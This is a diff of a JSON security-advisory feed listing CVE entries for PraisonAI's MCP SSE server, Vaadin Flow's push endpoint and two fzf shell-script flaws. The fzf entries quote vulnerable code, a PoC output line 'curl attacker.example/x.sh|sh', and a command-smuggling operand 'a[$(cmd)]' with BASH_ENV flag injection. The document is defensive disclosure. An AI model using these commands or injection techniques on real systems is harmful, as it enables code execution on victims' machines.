+      "summary": "PraisonAI ToolsMCPServer legacy SSE transport accepts attacker Host/Origin and exposes registered tools",
+      "description": "# PraisonAI ToolsMCPServer legacy SSE transport accepts attacker Host/Origin and exposes registered tools\n\n## Summary\n\n`praisonaiagents.mcp.ToolsMCPServer.run_sse()` builds a Starlette MCP\nHTTP+SSE server around `mcp.server.sse.SseServerTransport`. The server exposes\n`/sse` and `/messages/`, but it does not validate `Origin`, does not validate\n`Host`, and does not require any authentication.\n\nThis is reachable through supported PraisonAI code paths that wrap configured\nMCP server tools and re-expose them over legacy SSE:\n\n- `praisonai mcp run <name> --transport sse`\n- `praisonai serve mcp --name <name> --transport sse`\n- direct use of `ToolsMCPServer(...).run_sse(...)` or\n  `launch_tools_mcp_server(..., transport=\"sse\")`\n\nA malicious website can use DNS rebinding against a local or internal\nPraisonAI SSE MCP server and send requests with attacker-controlled `Host` and\n`Origin` headers. The local PoV binds only to `127.0.0.1`, sends an attacker\n`Host` and `Origin`, lists the registered tool, and invokes it successfully.\n\nThe same attacker `Origin` is rejected by PraisonAI's current Streamable HTTP\ntransport with HTTP 403. The vulnerability is therefore a sibling transport\nguard gap in the legacy SSE wrapper, not intended behavior.\n\n## Affected product\n\n- Repository: `MervinPraison/PraisonAI`\n- Packages:\n  - `praisonaiagents`\n  - `praisonai`\n- Primary component:\n  `src/praisonai-agents/praisonaiagents/mcp/mcp_server.py`\n- CLI wrappers:\n  - `src/praisonai/praisonai/cli/commands/mcp.py`\n  - `src/praisonai/praisonai/cli/commands/serve.py`\n- Latest verified release/current head:\n  - `praisonaiagents 1.6.58`\n  - `PraisonAI 4.6.58`\n  - repo head `1ad58ca02975ff1398efeda694ea2ab78f20cf3e`\n\nSuggested affected ranges:\n\n- `praisonaiagents >= 0.6.0, <= 1.6.58`\n- `praisonai >= 3.10.0, <= 4.6.58`\n\nNo fixed version is known at submission time.\n\nConfirmed source sweep:\n\n```text\nv3.0.0   ToolsMCPServer.run_sse helper present, no Origin/Host/auth checks\nv3.10.0  praisonai mcp run --transport sse wraps configured tools into helper\nv3.12.3  praisonai serve mcp --name --transport sse wraps configured tools\nv4.0.0   same vulnerable helper and CLI wrapping paths\nv4.4.12  same vulnerable helper and CLI wrapping paths\nv4.5.0   same vulnerable helper and CLI wrapping paths\nv4.5.56  same vulnerable helper and CLI wrapping paths\nv4.5.139 same vulnerable helper and CLI wrapping paths\nv4.6.57  same vulnerable helper and CLI wrapping paths\nv4.6.58  same vulnerable helper and dynamic PoV ",
+      "publishedAt": "2026-06-18T13:52:40Z",
+      "updatedAt": "2026-12-19T01:21:51Z",
+      "url": "https://github.com/advisories/GHSA-vmf9-xx9w-86wx",
+      "references": [
+        "https://github.com/MervinPraison/PraisonAI/security/advisories/GHSA-vmf9-xx9w-86wx",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-57112",
+        "https://github.com/MervinPraison/PraisonAI/commit/2adfe7e8323f6deec66925cf15a885b6238895e9",
+        "https://github.com/MervinPraison/PraisonAI/releases/tag/v4.6.59",
+        "https://github.com/pypa/advisory-database/tree/main/vulns/praisonai/PYSEC-2026-3521.yaml",
+        "https://github.com/pypa/advisory-database/tree/main/vulns/praisonaiagents/PYSEC-2026-3534.yaml",
+        "https://pypi.org/project/praisonai",
+        "https://pypi.org/project/praisonaiagents",
+        "https://github.com/advisories/GHSA-vmf9-xx9w-86wx"
+      ],
+      "patchUrls": [
+        "https://github.com/MervinPraison/PraisonAI/commit/2adfe7e8323f6deec66925cf15a885b6238895e9"
+      ],
+      "packages": [
+        {
+          "ecosystem": "pip",
+          "name": "praisonai",
+          "ge": "3.10.0",
+          "lt": "4.6.59",
+          "id": "CVE-2026-57112",
+          "ghsaId": "GHSA-vmf9-xx9w-86wx",
+          "cve": "CVE-2026-57112",
+          "cwe": "CWE-306",
+          "sev": "high",
+          "note": "PraisonAI ToolsMCPServer legacy SSE transport accepts attacker Host/Origin and exposes registered tools"
+        },
+        {
+          "ecosystem": "pip",
+          "name": "praisonaiagents",
+          "ge": "0.6.0",
+          "lt": "1.6.59",
+          "id": "CVE-2026-57112",
+          "ghsaId": "GHSA-vmf9-xx9w-86wx",
+          "cve": "CVE-2026-57112",
+          "cwe": "CWE-306",
+          "sev": "high",
+          "note": "PraisonAI ToolsMCPServer legacy SSE transport accepts attacker Host/Origin and exposes registered tools"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0023
+    },
+    {
+      "id": "CVE-2026-110737",
+      "ghsaId": "GHSA-gw7g-m6j7-48mw",
+      "cve": "CVE-2026-110737",
+      "cwe": "CWE-346",
+      "sev": "low",
+      "summary": "Vaadin Flow push endpoint permits cross-origin reads",
+      "description": "The push endpoint of a Vaadin application that uses server push reflects the request Origin into the Access-Control-Allow-Origin response header and allows credentials, because Flow configures Atmosphere with DROP_ACCESS_CONTROL_ALLOW_ORIGIN_HEADER set to false and its CorsInterceptor then echoes whatever Origin the request carries. A page on any origin can therefore make a cross origin request to that endpoint with the user's cookies and read the response, although reading anything useful also requires the push identifier of that session. Applications that do not use @Push are not affected, and neither is the WebSocket transport. The behaviour was introduced in January 2015 and is present in every Flow release and in Vaadin Framework from 7.1.0, which is when push was added.\n\n**Workaround**\n\nSet the servlet init parameter org.atmosphere.cpr.dropAccessControlAllowOriginHeader to true on the Vaadin servlet, which stops the header being emitted without upgrading. In a Spring Boot application the Vaadin servlet has to be registered explicitly for the parameter to be applied.\n\n**CVSS v4.0**\n\n`CVSS:4.0/AV:N/AC:H/AT:N/PR:N/UI:P/VC:L/VI:N/VA:N/SC:N/SI:N/SA:N` 2.3 Low\n\n**References**\n\n- https://vaadin.com/security/cve-2026-110737\n- https://github.com/vaadin/flow/issues/26214\n- https://github.com/vaadin/flow/pull/26215",
+      "publishedAt": "2026-12-18T23:17:25Z",
+      "updatedAt": "2026-12-18T23:17:33Z",
+      "url": "https://github.com/advisories/GHSA-gw7g-m6j7-48mw",
+      "references": [
+        "https://github.com/vaadin/flow/security/advisories/GHSA-gw7g-m6j7-48mw",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-110737",
+        "https://github.com/vaadin/flow/issues/26214",
+        "https://github.com/vaadin/flow/pull/26215",
+        "https://github.com/vaadin/flow/commit/810b190b71049321edebc71c97323335cf780964",
+        "https://github.com/vaadin/flow/commit/81a012d1f19d0f35658897a22b2fd87594ef6ca6",
+        "https://github.com/vaadin/flow/commit/8f28e761c58f0085007a92e99c2ef0885957353e",
+        "https://github.com/vaadin/flow/commit/9ecefecc5bc9344d024ebf4a4c7839d65e6ba331",
+        "https://github.com/vaadin/flow/commit/aca558fdc79247afe8320f5284f26826b6412255",
+        "https://github.com/vaadin/flow/commit/b5391e5d79803251d2cf7616de60fbca0ad0cc46",
+        "https://github.com/vaadin/flow/commit/c76778a9ad3236e57b343857bcd4d06191034547",
+        "https://github.com/vaadin/flow/commit/ccc6746ad02821add864d94d7f0bd5db9fde9198"
+      ],
+      "patchUrls": [
+        "https://github.com/vaadin/flow/pull/26215",
+        "https://github.com/vaadin/flow/commit/810b190b71049321edebc71c97323335cf780964",
+        "https://github.com/vaadin/flow/commit/81a012d1f19d0f35658897a22b2fd87594ef6ca6",
+        "https://github.com/vaadin/flow/commit/8f28e761c58f0085007a92e99c2ef0885957353e",
+        "https://github.com/vaadin/flow/commit/9ecefecc5bc9344d024ebf4a4c7839d65e6ba331",
+        "https://github.com/vaadin/flow/commit/aca558fdc79247afe8320f5284f26826b6412255"
+      ],
+      "packages": [
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin",
+          "ge": "14.14.0",
+          "lt": "14.14.8",
+          "id": "CVE-2026-110737",
+          "ghsaId": "GHSA-gw7g-m6j7-48mw",
+          "cve": "CVE-2026-110737",
+          "cwe": "CWE-346",
+          "sev": "low",
+          "note": "Vaadin Flow push endpoint permits cross-origin reads"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin",
+          "ge": "23.6.0",
+          "lt": "23.6.17",
+          "id": "CVE-2026-110737",
+          "ghsaId": "GHSA-gw7g-m6j7-48mw",
+          "cve": "CVE-2026-110737",
+          "cwe": "CWE-346",
+          "sev": "low",
+          "note": "Vaadin Flow push endpoint permits cross-origin reads"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin",
+          "ge": "24.4.0",
+          "lt": "24.4.26",
+          "id": "CVE-2026-110737",
+          "ghsaId": "GHSA-gw7g-m6j7-48mw",
+          "cve": "CVE-2026-110737",
+          "cwe": "CWE-346",
+          "sev": "low",
+          "note": "Vaadin Flow push endpoint permits cross-origin reads"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin",
+          "ge": "24.5.0",
+          "le": "24.5.15",
+          "id": "CVE-2026-110737",
+          "ghsaId": "GHSA-gw7g-m6j7-48mw",
+          "cve": "CVE-2026-110737",
+          "cwe": "CWE-346",
+          "sev": "low",
+          "note": "Vaadin Flow push endpoint permits cross-origin reads"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin",
+          "ge": "24.6.0",
+          "le": "24.6.13",
+          "id": "CVE-2026-110737",
+          "ghsaId": "GHSA-gw7g-m6j7-48mw",
+          "cve": "CVE-2026-110737",
+          "cwe": "CWE-346",
+          "sev": "low",
+          "note": "Vaadin Flow push endpoint permits cross-origin reads"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin",
+          "ge": "24.7.0",
+          "lt": "24.7.17",
+          "id": "CVE-2026-110737",
+          "ghsaId": "GHSA-gw7g-m6j7-48mw",
+          "cve": "CVE-2026-110737",
+          "cwe": "CWE-346",
+          "sev": "low",
+          "note": "Vaadin Flow push endpoint permits cross-origin reads"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin",
+          "ge": "24.8.0",
+          "le": "24.8.17",
+          "id": "CVE-2026-110737",
+          "ghsaId": "GHSA-gw7g-m6j7-48mw",
+          "cve": "CVE-2026-110737",
+          "cwe": "CWE-346",
+          "sev": "low",
+          "note": "Vaadin Flow push endpoint permits cross-origin reads"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin",
+          "ge": "24.9.0",
+          "lt": "24.9.24",
+          "id": "CVE-2026-110737",
+          "ghsaId": "GHSA-gw7g-m6j7-48mw",
+          "cve": "CVE-2026-110737",
+          "cwe": "CWE-346",
+          "sev": "low",
+          "note": "Vaadin Flow push endpoint permits cross-origin reads"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin",
+          "ge": "24.10.0",
+          "lt": "24.10.12",
+          "id": "CVE-2026-110737",
+          "ghsaId": "GHSA-gw7g-m6j7-48mw",
+          "cve": "CVE-2026-110737",
+          "cwe": "CWE-346",
+          "sev": "low",
+          "note": "Vaadin Flow push endpoint permits cross-origin reads"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin",
+          "ge": "25.0.0",
+          "le": "25.0.13",
+          "id": "CVE-2026-110737",
+          "ghsaId": "GHSA-gw7g-m6j7-48mw",
+          "cve": "CVE-2026-110737",
+          "cwe": "CWE-346",
+          "sev": "low",
+          "note": "Vaadin Flow push endpoint permits cross-origin reads"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin",
+          "ge": "25.1.0",
+          "le": "25.1.13",
+          "id": "CVE-2026-110737",
+          "ghsaId": "GHSA-gw7g-m6j7-48mw",
+          "cve": "CVE-2026-110737",
+          "cwe": "CWE-346",
+          "sev": "low",
+          "note": "Vaadin Flow push endpoint permits cross-origin reads"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin",
+          "ge": "25.2.0",
+          "lt": "25.2.11",
+          "id": "CVE-2026-110737",
+          "ghsaId": "GHSA-gw7g-m6j7-48mw",
+          "cve": "CVE-2026-110737",
+          "cwe": "CWE-346",
+          "sev": "low",
+          "note": "Vaadin Flow push endpoint permits cross-origin reads"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin",
+          "ge": "25.3.0",
+          "lt": "25.3.3",
+          "id": "CVE-2026-110737",
+          "ghsaId": "GHSA-gw7g-m6j7-48mw",
+          "cve": "CVE-2026-110737",
+          "cwe": "CWE-346",
+          "sev": "low",
+          "note": "Vaadin Flow push endpoint permits cross-origin reads"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-core",
+          "ge": "14.14.0",
+          "lt": "14.14.8",
+          "id": "CVE-2026-110737",
+          "ghsaId": "GHSA-gw7g-m6j7-48mw",
+          "cve": "CVE-2026-110737",
+          "cwe": "CWE-346",
+          "sev": "low",
+          "note": "Vaadin Flow push endpoint permits cross-origin reads"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-core",
+          "ge": "23.6.0",
+          "lt": "23.6.17",
+          "id": "CVE-2026-110737",
+          "ghsaId": "GHSA-gw7g-m6j7-48mw",
+          "cve": "CVE-2026-110737",
+          "cwe": "CWE-346",
+          "sev": "low",
+          "note": "Vaadin Flow push endpoint permits cross-origin reads"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-core",
+          "ge": "24.4.0",
+          "lt": "24.4.26",
+          "id": "CVE-2026-110737",
+          "ghsaId": "GHSA-gw7g-m6j7-48mw",
+          "cve": "CVE-2026-110737",
+          "cwe": "CWE-346",
+          "sev": "low",
+          "note": "Vaadin Flow push endpoint permits cross-origin reads"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-core",
+          "ge": "24.5.0",
+          "le": "24.5.15",
+          "id": "CVE-2026-110737",
+          "ghsaId": "GHSA-gw7g-m6j7-48mw",
+          "cve": "CVE-2026-110737",
+          "cwe": "CWE-346",
+          "sev": "low",
+          "note": "Vaadin Flow push endpoint permits cross-origin reads"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-core",
+          "ge": "24.6.0",
+          "le": "24.6.13",
+          "id": "CVE-2026-110737",
+          "ghsaId": "GHSA-gw7g-m6j7-48mw",
+          "cve": "CVE-2026-110737",
+          "cwe": "CWE-346",
+          "sev": "low",
+          "note": "Vaadin Flow push endpoint permits cross-origin reads"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-core",
+          "ge": "24.7.0",
+          "lt": "24.7.17",
+          "id": "CVE-2026-110737",
+          "ghsaId": "GHSA-gw7g-m6j7-48mw",
+          "cve": "CVE-2026-110737",
+          "cwe": "CWE-346",
+          "sev": "low",
+          "note": "Vaadin Flow push endpoint permits cross-origin reads"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-core",
+          "ge": "24.8.0",
+          "le": "24.8.17",
+          "id": "CVE-2026-110737",
+          "ghsaId": "GHSA-gw7g-m6j7-48mw",
+          "cve": "CVE-2026-110737",
+          "cwe": "CWE-346",
+          "sev": "low",
+          "note": "Vaadin Flow push endpoint permits cross-origin reads"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-core",
+          "ge": "24.9.0",
+          "lt": "24.9.24",
+          "id": "CVE-2026-110737",
+          "ghsaId": "GHSA-gw7g-m6j7-48mw",
+          "cve": "CVE-2026-110737",
+          "cwe": "CWE-346",
+          "sev": "low",
+          "note": "Vaadin Flow push endpoint permits cross-origin reads"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-core",
+          "ge": "24.10.0",
+          "lt": "24.10.12",
+          "id": "CVE-2026-110737",
+          "ghsaId": "GHSA-gw7g-m6j7-48mw",
+          "cve": "CVE-2026-110737",
+          "cwe": "CWE-346",
+          "sev": "low",
+          "note": "Vaadin Flow push endpoint permits cross-origin reads"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-core",
+          "ge": "25.0.0",
+          "le": "25.0.13",
+          "id": "CVE-2026-110737",
+          "ghsaId": "GHSA-gw7g-m6j7-48mw",
+          "cve": "CVE-2026-110737",
+          "cwe": "CWE-346",
+          "sev": "low",
+          "note": "Vaadin Flow push endpoint permits cross-origin reads"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-core",
+          "ge": "25.1.0",
+          "le": "25.1.13",
+          "id": "CVE-2026-110737",
+          "ghsaId": "GHSA-gw7g-m6j7-48mw",
+          "cve": "CVE-2026-110737",
+          "cwe": "CWE-346",
+          "sev": "low",
+          "note": "Vaadin Flow push endpoint permits cross-origin reads"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-core",
+          "ge": "25.2.0",
+          "lt": "25.2.11",
+          "id": "CVE-2026-110737",
+          "ghsaId": "GHSA-gw7g-m6j7-48mw",
+          "cve": "CVE-2026-110737",
+          "cwe": "CWE-346",
+          "sev": "low",
+          "note": "Vaadin Flow push endpoint permits cross-origin reads"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-core",
+          "ge": "25.3.0",
+          "lt": "25.3.3",
+          "id": "CVE-2026-110737",
+          "ghsaId": "GHSA-gw7g-m6j7-48mw",
+          "cve": "CVE-2026-110737",
+          "cwe": "CWE-346",
+          "sev": "low",
+          "note": "Vaadin Flow push endpoint permits cross-origin reads"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:flow-server",
+          "ge": "2.13.0",
+          "lt": "2.13.8",
+          "id": "CVE-2026-110737",
+          "ghsaId": "GHSA-gw7g-m6j7-48mw",
+          "cve": "CVE-2026-110737",
+          "cwe": "CWE-346",
+          "sev": "low",
+          "note": "Vaadin Flow push endpoint permits cross-origin reads"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:flow-server",
+          "ge": "23.6.0",
+          "lt": "23.6.16",
+          "id": "CVE-2026-110737",
+          "ghsaId": "GHSA-gw7g-m6j7-48mw",
+          "cve": "CVE-2026-110737",
+          "cwe": "CWE-346",
+          "sev": "low",
+          "note": "Vaadin Flow push endpoint permits cross-origin reads"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:flow-server",
+          "ge": "24.4.0",
+          "lt": "24.4.19",
+          "id": "CVE-2026-110737",
+          "ghsaId": "GHSA-gw7g-m6j7-48mw",
+          "cve": "CVE-2026-110737",
+          "cwe": "CWE-346",
+          "sev": "low",
+          "note": "Vaadin Flow push endpoint permits cross-origin reads"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:flow-server",
+          "ge": "24.5.0",
+          "le": "24.5.17",
+          "id": "CVE-2026-110737",
+          "ghsaId": "GHSA-gw7g-m6j7-48mw",
+          "cve": "CVE-2026-110737",
+          "cwe": "CWE-346",
+          "sev": "low",
+          "note": "Vaadin Flow push endpoint permits cross-origin reads"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:flow-server",
+          "ge": "24.6.0",
+          "le": "24.6.14",
+          "id": "CVE-2026-110737",
+          "ghsaId": "GHSA-gw7g-m6j7-48mw",
+          "cve": "CVE-2026-110737",
+          "cwe": "CWE-346",
+          "sev": "low",
+          "note": "Vaadin Flow push endpoint permits cross-origin reads"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:flow-server",
+          "ge": "24.7.0",
+          "lt": "24.7.16",
+          "id": "CVE-2026-110737",
+          "ghsaId": "GHSA-gw7g-m6j7-48mw",
+          "cve": "CVE-2026-110737",
+          "cwe": "CWE-346",
+          "sev": "low",
+          "note": "Vaadin Flow push endpoint permits cross-origin reads"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:flow-server",
+          "ge": "24.8.0",
+          "le": "24.8.16",
+          "id": "CVE-2026-110737",
+          "ghsaId": "GHSA-gw7g-m6j7-48mw",
+          "cve": "CVE-2026-110737",
+          "cwe": "CWE-346",
+          "sev": "low",
+          "note": "Vaadin Flow push endpoint permits cross-origin reads"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:flow-server",
+          "ge": "24.9.0",
+          "lt": "24.9.29",
+          "id": "CVE-2026-110737",
+          "ghsaId": "GHSA-gw7g-m6j7-48mw",
+          "cve": "CVE-2026-110737",
+          "cwe": "CWE-346",
+          "sev": "low",
+          "note": "Vaadin Flow push endpoint permits cross-origin reads"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:flow-server",
+          "ge": "24.10.0",
+          "lt": "24.10.15",
+          "id": "CVE-2026-110737",
+          "ghsaId": "GHSA-gw7g-m6j7-48mw",
+          "cve": "CVE-2026-110737",
+          "cwe": "CWE-346",
+          "sev": "low",
+          "note": "Vaadin Flow push endpoint permits cross-origin reads"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:flow-server",
+          "ge": "25.0.0",
+          "le": "25.0.15",
+          "id": "CVE-2026-110737",
+          "ghsaId": "GHSA-gw7g-m6j7-48mw",
+          "cve": "CVE-2026-110737",
+          "cwe": "CWE-346",
+          "sev": "low",
+          "note": "Vaadin Flow push endpoint permits cross-origin reads"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:flow-server",
+          "ge": "25.1.0",
+          "lt": "25.1.19",
+          "id": "CVE-2026-110737",
+          "ghsaId": "GHSA-gw7g-m6j7-48mw",
+          "cve": "CVE-2026-110737",
+          "cwe": "CWE-346",
+          "sev": "low",
+          "note": "Vaadin Flow push endpoint permits cross-origin reads"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:flow-server",
+          "ge": "25.2.0",
+          "lt": "25.2.13",
+          "id": "CVE-2026-110737",
+          "ghsaId": "GHSA-gw7g-m6j7-48mw",
+          "cve": "CVE-2026-110737",
+          "cwe": "CWE-346",
+          "sev": "low",
+          "note": "Vaadin Flow push endpoint permits cross-origin reads"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:flow-server",
+          "ge": "25.3.0",
+          "lt": "25.3.4",
+          "id": "CVE-2026-110737",
+          "ghsaId": "GHSA-gw7g-m6j7-48mw",
+          "cve": "CVE-2026-110737",
+          "cwe": "CWE-346",
+          "sev": "low",
+          "note": "Vaadin Flow push endpoint permits cross-origin reads"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-server",
+          "ge": "7.1.0",
+          "lt": "7.7.55",
+          "id": "CVE-2026-110737",
+          "ghsaId": "GHSA-gw7g-m6j7-48mw",
+          "cve": "CVE-2026-110737",
+          "cwe": "CWE-346",
+          "sev": "low",
+          "note": "Vaadin Flow push endpoint permits cross-origin reads"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-server",
+          "ge": "8.0.0",
+          "lt": "8.32.2",
+          "id": "CVE-2026-110737",
+          "ghsaId": "GHSA-gw7g-m6j7-48mw",
+          "cve": "CVE-2026-110737",
+          "cwe": "CWE-346",
+          "sev": "low",
+          "note": "Vaadin Flow push endpoint permits cross-origin reads"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-server-mpr-jakarta",
+          "ge": "7.7.36",
+          "lt": "7.7.55",
+          "id": "CVE-2026-110737",
+          "ghsaId": "GHSA-gw7g-m6j7-48mw",
+          "cve": "CVE-2026-110737",
+          "cwe": "CWE-346",
+          "sev": "low",
+          "note": "Vaadin Flow push endpoint permits cross-origin reads"
+        },
+        {
+          "ecosystem": "maven",
+          "name": "com.vaadin:vaadin-server-mpr-jakarta",
+          "ge": "8.18.0",
+          "lt": "8.32.2",
+          "id": "CVE-2026-110737",
+          "ghsaId": "GHSA-gw7g-m6j7-48mw",
+          "cve": "CVE-2026-110737",
+          "cwe": "CWE-346",
+          "sev": "low",
+          "note": "Vaadin Flow push endpoint permits cross-origin reads"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0023
     },
     {
       "id": "CVE-2026-87975",
@@ -52976,721 +55276,6 @@
       ],
       "kev": false,
       "epss": 0.0019
-    },
-    {
-      "id": "CVE-2026-121717",
-      "ghsaId": "GHSA-7rj6-7pqx-v7rm",
-      "cve": "CVE-2026-121717",
-      "cwe": "CWE-59",
-      "sev": "medium",
-      "summary": "fzf: Predictable FIFO path in zsh completion allows local symlink attack / arbitrary file overwrite as the victim user (_fzf_feed_fifo)",
-      "description": "### Summary\n\n`shell/completion.zsh` feeds every trigger-driven zsh completion through a FIFO at a predictable, PID-based path in shared `/tmp` (`fzf-complete-fifo-$$`), without checking the failure of `rm -f`/`mkfifo`. On a multi-user host, another local user can pre-create that path as a symlink to a victim-writable file (e.g. `~/.bashrc`), causing the victim's own completion to overwrite it with the completion stream — with attacker-influenced content (e.g. via process names in `ps` output), escalating to code execution at the victim's next login. A pre-created plain FIFO instead leaks/blocks on the completion stream.\n\n### Reporter / Credits:\nSai Sreewathsa Kovalluri, Shon Babu and Kannan K (Researchers), Innspark Solutions https://innspark.in/\n\n### Details\n\n`shell/completion.zsh` (tag 0.74.4, commit a140afeb):\n\n- line ~246: `fifo=\"${TMPDIR:-/tmp}/fzf-complete-fifo-$$\"` — predictable name; shell PIDs are low/guessable and a wide range can be pre-created.\n- lines 216-220, verbatim:\n\n```zsh\n_fzf_feed_fifo() {\n  command rm -f \"$1\"     # fails (EPERM) on an attacker-owned entry in sticky /tmp — error ignored\n  mkfifo \"$1\"            # fails (EEXIST) — exit status unchecked\n  cat <&0 > \"$1\" &|      # follows the attacker symlink / blocks on the attacker FIFO\n}\n```\n\nAttack modes (no race required):\n\n1. **File clobber → code execution:** `> \"$1\"` follows a pre-created symlink, truncating/overwriting a victim-writable file with the completion input stream using the victim's privileges. For kill-completion the stream includes attacker-influenced process names, so planted lines can land in the victim's startup file.\n2. **Information leak / hang:** a pre-created plain FIFO makes the victim's `cat` block until the attacker reads the stream (full `ps` output, host lists, variable names).\n\n### PoC\n\nMechanism verified with the function extracted byte-for-byte from `shell/completion.zsh` (only `&|` → `&`, a syntax port irrelevant to the flaw), reproducing the cross-user `/tmp` precondition via an entry the victim cannot remove (identical to sticky `/tmp` semantics for an attacker-owned entry):\n\n```console\nrm: cannot remove '.../fzf-complete-fifo-4242': Permission denied\nmkfifo: cannot create fifo '.../fzf-complete-fifo-4242': File exists\n\n=== victim file AFTER the victim's completion ran ===\nevil-process; curl attacker.example/x.sh|sh; :\nother-stream-data\n```\n\nThe file was overwritten despite both `rm` and `mkfifo` failing. A self-contained reproducer was provided by em",
-      "publishedAt": "2026-11-19T22:43:12Z",
-      "updatedAt": "2026-11-19T22:43:12Z",
-      "url": "https://github.com/advisories/GHSA-7rj6-7pqx-v7rm",
-      "references": [
-        "https://github.com/junegunn/fzf/security/advisories/GHSA-7rj6-7pqx-v7rm",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-121717",
-        "https://github.com/junegunn/fzf/commit/cbc11e4d9591e1fa47fb9d8711b18b74d625746e",
-        "https://github.com/junegunn/fzf/releases/tag/v0.74.5",
-        "https://github.com/advisories/GHSA-7rj6-7pqx-v7rm"
-      ],
-      "patchUrls": [
-        "https://github.com/junegunn/fzf/commit/cbc11e4d9591e1fa47fb9d8711b18b74d625746e"
-      ],
-      "packages": [
-        {
-          "ecosystem": "go",
-          "name": "github.com/junegunn/fzf",
-          "lt": "0.74.5",
-          "id": "CVE-2026-121717",
-          "ghsaId": "GHSA-7rj6-7pqx-v7rm",
-          "cve": "CVE-2026-121717",
-          "cwe": "CWE-59",
-          "sev": "medium",
-          "note": "fzf: Predictable FIFO path in zsh completion allows local symlink attack / arbitrary file overwrite as the victim user (_fzf_feed_fifo)"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0019
-    },
-    {
-      "id": "CVE-2026-121716",
-      "ghsaId": "GHSA-w6x2-f5m4-xw82",
-      "cve": "CVE-2026-121716",
-      "cwe": "CWE-78",
-      "sev": "high",
-      "summary": "fzf: Arbitrary command execution via bash arithmetic expansion on unvalidated layout size in fzf-tmux (-l/-u attached value)",
-      "description": "### Summary\n\n`bin/fzf-tmux` fails to validate layout size values given in the *attached* form (e.g. `-l50`). For `-l`/`-u` these values reach bash arithmetic expansion (`$(( max - size ))`), where an operand like `a[$(cmd)]` executes `cmd` as the invoking user during option parsing — before any tmux interaction and even outside tmux. A second sink embeds unvalidated popup geometry (`-x/-y/-w/-h/-p`) into an unquoted `tmux popup ... $opt ...` invocation, allowing injection of tmux flags such as `-e BASH_ENV=<path>` (command execution via non-interactive bash sourcing `$BASH_ENV`).\n\n### Reporter / Credits:\nSai Sreewathsa Kovalluri, Shon Babu and Kannan K (Researchers), Innspark Solutions https://innspark.in/\n\n### Details\n\nIn `bin/fzf-tmux` (tag 0.74.4, commit a140afeb), the option parser validates size values with a regex (`^[0-9%,]+$` / `^[A-Z]$`) only for the separate-argument form (line 82). The attached form is captured unvalidated at line 80:\n\n```bash\nif [[ ${#arg} -gt 2 ]]; then\n  size=\"${arg:2}\"                       # no validation\nelse\n  if [[ $1 =~ ^[0-9%,]+$ ]] || [[ $1 =~ ^[A-Z]$ ]]; then   # only separate form validated\n```\n\nFor `-l` and `-u`, `swap` is non-empty (lines 68/75), so `size` reaches arithmetic evaluation:\n\n- line 120: `size=$((max - size))` (non-percent values)\n- line 102: `opt=\"$opt -l $((100 - size))%\"` (percent, tmux >= 3.2)\n- line 108: `opt=\"$opt -p $((100 - size))\"` (percent, tmux < 3.2)\n\nBash arithmetic expands array subscripts, so `a[$(command)]` runs `command`. Verified end-to-end against the unmodified script (see PoC).\n\nSecond sink (same root cause): `opt` is used unquoted at line 236 (`tmux popup -d \"$PWD\" $opt \"bash $argsf\"`) and line 249, so a geometry value containing spaces injects extra tmux flags, e.g. `-e BASH_ENV=/path/to/script`.\n\n### PoC\n\nVerified on 0.74.4 (no tmux or fzf binary needed — a stub `fzf` on PATH suffices because the sink fires during bash argument parsing):\n\n```console\n$ bash 